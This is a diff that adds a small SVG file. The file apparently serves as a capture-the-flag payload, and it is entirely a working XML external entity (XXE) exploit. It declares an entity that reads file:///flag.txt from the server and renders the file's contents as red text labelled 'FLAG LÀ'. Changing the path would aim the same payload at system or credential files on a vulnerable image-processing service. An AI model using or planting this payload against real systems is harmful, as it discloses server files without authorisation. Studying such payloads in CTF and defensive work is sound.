@@ -1,0 +1,7 @@
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "file:///flag.txt">
+]>
+<svg width="800" height="200" xmlns="http://www.w3.org/2000/svg">
+  <text x="20" y="50" font-family="monospace" font-size="20" fill="red">FLAG LÀ: &xxe;</text>
+</svg>
